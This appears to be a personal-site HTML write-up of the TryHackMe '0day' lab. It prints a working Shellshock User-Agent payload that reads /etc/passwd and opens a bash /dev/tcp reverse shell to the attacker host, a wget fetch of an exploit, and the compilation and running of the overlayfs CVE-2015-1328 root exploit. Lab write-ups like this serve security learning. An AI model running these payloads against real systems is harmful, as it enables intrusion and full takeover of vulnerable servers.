@@ -1,0 +1,241 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="description" content="Writeup of the TryHackMe room 0day using Shellshock, a bash reverse shell, and local privilege escalation via overlayfs (CVE-2015-1328).">
+<link rel="canonical" href="https://williamlarsen.dk/en/ctf/0day/">
+<link rel="alternate" hreflang="da" href="https://williamlarsen.dk/ctf/0day/">
+<link rel="alternate" hreflang="en" href="https://williamlarsen.dk/en/ctf/0day/">
+<link rel="alternate" hreflang="x-default" href="https://williamlarsen.dk/ctf/0day/">
+<meta property="og:title" content="0day, CTF writeup | William Larsen">
+<meta property="og:description" content="Exploitation challenge with Shellshock and privilege escalation via overlayfs.">
+<meta property="og:image" content="https://williamlarsen.dk/image.png">
+<meta property="og:image:width" content="2400">
+<meta property="og:image:height" content="1260">
+<meta property="og:image:alt" content="William Larsen, cybersecurity and software development">
+<meta property="og:url" content="https://williamlarsen.dk/en/ctf/0day/">
+<meta property="og:type" content="article">
+<meta property="og:locale" content="en_US">
+<meta property="og:locale:alternate" content="da_DK">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="0day, CTF writeup | William Larsen">
+<meta name="twitter:description" content="Exploitation challenge with Shellshock and privilege escalation via overlayfs.">
+<meta name="twitter:image" content="https://williamlarsen.dk/image.png">
+<meta name="twitter:image:alt" content="William Larsen, cybersecurity and software development">
+<meta name="theme-color" content="#131517">
+<title>0day, CTF writeup | William Larsen</title>
+<link rel="icon" type="image/svg+xml" href="/favicon.svg">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Instrument+Sans:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/nav.css">
+<link rel="stylesheet" href="/site.css">
+<script src="/nav.js" defer></script>
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "TechArticle",
+  "headline": "0day, CTF writeup",
+  "description": "Exploitation challenge with Shellshock and privilege escalation via overlayfs.",
+  "url": "https://williamlarsen.dk/en/ctf/0day/",
+  "inLanguage": "en",
+  "author": { "@type": "Person", "name": "William Larsen", "url": "https://williamlarsen.dk/en/" },
+  "publisher": { "@type": "Person", "name": "William Larsen", "url": "https://williamlarsen.dk/en/" },
+  "about": ["Capture The Flag", "Shellshock", "CVE-2014-6271", "CVE-2015-1328", "Overlayfs"],
+  "isPartOf": { "@type": "CollectionPage", "name": "CTF and writeups", "url": "https://williamlarsen.dk/en/ctf/" }
+}
+</script>
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "BreadcrumbList",
+  "itemListElement": [
+    { "@type": "ListItem", "position": 1, "name": "Home", "item": "https://williamlarsen.dk/en/" },
+    { "@type": "ListItem", "position": 2, "name": "CTF and writeups", "item": "https://williamlarsen.dk/en/ctf/" },
+    { "@type": "ListItem", "position": 3, "name": "0day", "item": "https://williamlarsen.dk/en/ctf/0day/" }
+  ]
+}
+</script>
+</head>
+<body>
+<a class="skip-link" href="#content">Skip to content</a>
+<header class="wx-header">
+  <div class="wx-header-inner">
+    <a class="wx-logo" href="/en/">WX7<span aria-hidden="true">.</span></a>
+    <nav class="wx-nav" id="wx-nav" aria-label="Primary navigation">
+      <a href="/en/">Home</a>
+      <a href="/en/projects/">Projects</a>
+      <a href="/en/certificates/">Certificates</a>
+      <a href="/en/ctf/" class="is-active" aria-current="page">CTF</a>
+    </nav>
+    <div class="wx-lang" role="group" aria-label="Language">
+      <a href="/ctf/0day/" hreflang="da" lang="da" aria-label="Skift til dansk">DA</a>
+      <span class="wx-lang-sep" aria-hidden="true">/</span>
+      <span class="wx-lang-current" aria-current="true">EN</span>
+    </div>
+    <button class="wx-menu-btn" type="button" aria-expanded="false" aria-controls="wx-nav" aria-label="Open menu">
+      <span></span><span></span><span></span>
+    </button>
+  </div>
+</header>
+<main id="content">
+  <div class="wrap page-hero">
+    <div class="case-body">
+  <nav class="breadcrumbs" aria-label="Breadcrumb">
+    <a href="/en/">Home</a><span aria-hidden="true">/</span><a href="/en/ctf/">CTF</a><span aria-hidden="true">/</span><span>0day</span>
+  </nav>
+  <p class="page-kicker">TryHackMe, writeup</p>
+  <h1>0day</h1>
+  <p class="lead">A classic two-stage Shellshock challenge: first a web service executing commands through CGI, then an outdated kernel that yields root. Along the way it was not the vulnerabilities themselves, but the practical details around them, that took the most time.</p>
+  <div class="meta-row">
+    <span class="meta-chip live">Solved</span>
+    <span class="meta-chip">Exploitation / Privilege Escalation</span>
+    <span class="meta-chip">TryHackMe</span>
+    <span class="meta-chip">2026</span>
+  </div>
+  <p class="stack-line">Shellshock, CVE-2014-6271, CVE-2015-1328, ffuf, Bash, GCC, Overlayfs</p>
+
+  <div class="writeup-note">Flags have been removed from this public version. The IP addresses are from a temporary TryHackMe lab and have no value outside the session, so they remain as captured.</div>
+
+  <article class="writeup-body">
+    <h2>The challenge</h2>
+    <blockquote>Root my secure Website, take a step into the history of hacking.</blockquote>
+    <p>Attacker machine: <code>10.112.75.160</code>. Target: <code>10.112.165.73</code>.</p>
+
+    <h2>1. Enumeration</h2>
+    <p>I started by looking for hidden CGI scripts inside <code>/cgi-bin/</code> using ffuf:</p>
+<pre><code>ffuf -w /usr/share/wordlists/SecLists/Discovery/Web-Content/common.txt \
+  -u http://10.112.165.73/cgi-bin/FUZZ -fc 404 -e .cgi</code></pre>
+    <p>A deliberate choice here was filtering out only <code>404</code> and not <code>403</code>. A 403 on a cgi-bin script can mean the script actually exists but cannot be executed or requires a different method. Filtering both codes risks hiding the exact finding you are looking for.</p>
+    <p>The scan turned up <code>test.cgi</code>, which became the starting point for the rest of the box.</p>
+
+    <h2>2. Confirming Shellshock</h2>
+    <p>The vulnerability is <code>CVE-2014-6271</code>. Bash misparses environment variables starting with a function definition like <code>() { :; };</code>, executing anything after the semicolon as shell commands. CGI scripts commonly expose request headers such as <code>User-Agent</code> as environment variables before invoking bash, making them an obvious injection point.</p>
+<pre><code>curl -H "user-agent: () { :; }; echo; echo; /bin/bash -c 'cat /etc/passwd'" \
+  http://10.112.165.73/cgi-bin/test.cgi</code></pre>
+    <p>The command returned the contents of <code>/etc/passwd</code>, confirming the vulnerability.</p>
+
+    <h2>3. Reverse shell payload</h2>
+    <p>I built the payload using bash's <code>/dev/tcp</code> and initially wrapped the IP address in curly braces:</p>
+<pre><code>curl -H "user-agent: () { :; }; /bin/bash -c 'bash -i &gt;&amp; /dev/tcp/{10.112.165.73}/8080 0&gt;&amp;1'" \
+  http://10.112.165.73/cgi-bin/test.cgi</code></pre>
+<pre><code>bash: {10.112.165.73}: Name or service not known
+bash: /dev/tcp/{10.112.165.73}/8080: Invalid argument</code></pre>
+    <p>Bash interpreted the braces as part of the host address, so the lookup failed. I rewrote the payload without braces and pointed the callback to my own machine.</p>
+
+    <h2>4. Metasploit attempt (abandoned path)</h2>
+    <p>In parallel I tried a Metasploit module (<code>linux/http/advantech_switch_bash_env_exec</code>) as an alternative path for exploiting Shellshock:</p>
+<pre><code>msf exploit(linux/http/advantech_switch_bash_env_exec) &gt; set RHOST 10.112.165.73
+msf exploit(linux/http/advantech_switch_bash_env_exec) &gt; set LHOST 10.112.75.160</code></pre>
+<pre><code>[!] Unknown datastore option: LHOST. Did you mean VHOST?</code></pre>
+    <p>The module's default payload did not use <code>LHOST</code> (either a bind shell or a non-staged payload without a callback), so the option did not exist. It is a good reminder to read <code>show options</code> and <code>show payloads</code> before setting variables. I dropped this path and continued with the manual curl exploit, since it fit the target better.</p>
+
+    <h2>5. Reverse shell on target</h2>
+    <p>I started a listener on my own machine:</p>
+<pre><code>nc -lvp 8080</code></pre>
+    <p>Then I sent the complete payload without braces, using my own IP as the callback target:</p>
+<pre><code>curl -H "user-agent: () { :; }; /bin/bash -c 'bash -i &gt;&amp; /dev/tcp/10.112.75.160/8080 0&gt;&amp;1'" \
+  http://10.112.165.73/cgi-bin/test.cgi</code></pre>
+    <p>This time the connection landed:</p>
+<pre><code>Connection received on ip-10-112-165-73.eu-central-1.compute.internal 39691
+bash: cannot set terminal process group (868): Inappropriate ioctl for device
+bash: no job control in this shell
+www-data@ubuntu:/usr/lib/cgi-bin$ whoami
+www-data</code></pre>
+    <p>The raw netcat shell lacked job control and a <code>TERM</code> variable, so I upgraded it to a full TTY:</p>
+<pre><code>python3 -c 'import pty; pty.spawn("/bin/bash")'</code></pre>
+
+    <h2>6. User flag</h2>
+    <p>The flag was located in <code>/home/ryan/user.txt</code> and is not reproduced here.</p>
+
+    <h2>7. Kernel and version identification</h2>
+<pre><code>uname -a</code></pre>
+<pre><code>Linux ubuntu 3.13.0-32-generic #57-Ubuntu SMP Tue Jul 15 03:51:08 UTC 2014 x86_64 GNU/Linux</code></pre>
+    <p>Kernel 3.13 is vulnerable to <code>CVE-2015-1328</code>, a privilege escalation flaw in Linux's <code>overlayfs</code> where missing permission checks when copying files between layers allow a local user to gain root.</p>
+
+    <h2>8. Transferring the exploit</h2>
+    <p>I fetched the exploit source with <code>searchsploit -m 37292</code> and served it from my own machine. The first attempt returned 404 because I started the server in a directory that did not contain the file:</p>
+<pre><code>python3 -m http.server 80</code></pre>
+<pre><code>cd /tmp
+wget http://10.112.75.160/37292.c</code></pre>
+<pre><code>HTTP request sent, awaiting response... 404 File not found</code></pre>
+    <p>That repeated a couple of times before I realized <code>http.server</code> only serves files from the directory it was started in. I moved the file into the served directory and fetched it again:</p>
+<pre><code>wget http://10.112.75.160/37292.c</code></pre>
+<pre><code>HTTP request sent, awaiting response... 200 OK
+Length: 4968 (4.9K) [text/plain]
+Saving to: '37292.c'</code></pre>
+
+    <h2>9. Missing compiler toolchain on target</h2>
+    <p>The first compile attempt failed because gcc could not locate its internal compiler:</p>
+<pre><code>gcc 37292.c</code></pre>
+<pre><code>gcc: error trying to exec 'cc1': execvp: No such file or directory</code></pre>
+    <p><code>$PATH</code> on the target did not include gcc's internal directory containing <code>cc1</code>:</p>
+<pre><code>echo $PATH
+/usr/local/bin:/usr/local/sbin:/usr/bin:/usr/sbin:/bin:/sbin:.</code></pre>
+    <p>I located it with <code>find</code> and pointed gcc there using <code>-B</code>:</p>
+<pre><code>find / -name "cc1" 2&gt;/dev/null</code></pre>
+<pre><code>/usr/lib/gcc/x86_64-linux-gnu/4.8/cc1</code></pre>
+<pre><code>gcc -B/usr/lib/gcc/x86_64-linux-gnu/4.8/ 37292.c -o exploit</code></pre>
+    <p>That resolved <code>cc1</code>, but uncovered a second issue: the linker could not be found either.</p>
+<pre><code>collect2: fatal error: cannot find 'ld'</code></pre>
+    <p>I found several variants of <code>ld</code>, and <code>/usr/bin/ld</code> was already in <code>$PATH</code> as a symlink to <code>ld.bfd</code>, which looked intact:</p>
+<pre><code>ls -la /usr/bin/ld
+file /usr/bin/ld</code></pre>
+<pre><code>lrwxrwxrwx 1 root root 6 Apr 25  2017 /usr/bin/ld -&gt; ld.bfd
+/usr/bin/ld: symbolic link to `ld.bfd'</code></pre>
+    <p><code>-B</code> alone did not resolve it consistently. Instead of passing individual paths, I exported a complete <code>$PATH</code> covering both standard system binaries and gcc's own directory so both <code>cc1</code> and <code>ld</code> could be found without extra flags:</p>
+<pre><code>export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/lib/gcc/x86_64-linux-gnu/4.8</code></pre>
+<pre><code>gcc 37292.c -o exploit
+chmod +x exploit</code></pre>
+
+    <h2>10. Privilege escalation</h2>
+    <p>The exploit abuses overlayfs to create <code>/etc/ld.so.preload</code> and inject a shared library executed with root privileges:</p>
+<pre><code>./exploit</code></pre>
+<pre><code>spawning threads
+mount #1
+mount #2
+child threads done
+/etc/ld.so.preload created
+creating shared library
+# whoami
+root</code></pre>
+
+    <h2>11. Root flag</h2>
+    <p>The flag was located in <code>/root/root.txt</code> and is not reproduced here.</p>
+
+    <h2>What I learned</h2>
+    <p>The technical vulnerability was not the hard part. Shellshock and the overlayfs exploit are both well documented and publicly available. What took time were the surrounding details: a payload that needed rewriting, an HTTP server running in the wrong directory, and a compiler on the target missing half of its own toolchain from <code>$PATH</code>.</p>
+    <p>The main takeaway was to read error messages literally and solve them one at a time. "no such file or directory" means exactly that, and <code>find</code> is the fastest way to tell whether something is actually missing or simply not in <code>$PATH</code>.</p>
+  </article>
+
+  <div class="writeup-footer">
+    <a href="/en/ctf/">All CTF writeups</a>
+    <span class="note">Flags have been removed. IP addresses are from a temporary THM lab.</span>
+  </div>
+    </div>
+  </div>
+</main>
+<footer class="site-footer">
+  <div class="wrap footer-inner">
+    <p>© 2026 William Larsen</p>
+    <nav class="footer-links" aria-label="Footer navigation">
+      <a href="/en/projects/">Projects</a>
+      <a href="/en/certificates/">Certificates</a>
+      <a href="/en/ctf/">CTF</a>
+      <a href="https://foto.williamlarsen.dk/en/">Photography</a>
+      <a href="https://github.com/Williamxx7">GitHub</a>
+      <a href="https://linkedin.com/in/william-larsen-5b12002a0/">LinkedIn</a>
+      <a href="mailto:william@aekko.com">Email</a>
+      <a href="tel:+4522417026">+45 22 41 70 26</a>
+    </nav>
+  </div>
+</footer>
+<div class="pixel-chat">
+  <div class="pixel-chat-bubble" role="status" aria-hidden="true">Ask about William</div>
+  <div data-pixel-william data-chat-trigger="true" data-scale="3"></div>
+</div>
+<script src="/pixel-william.js" defer></script>
+<script src="/widget.js" data-endpoint="https://william-chat.williamlarsen2005.workers.dev" data-contact="https://williamlarsen.dk/en/#contact" data-hide-button="true" data-pixel-trigger="true" defer></script>
+</body>
+</html>
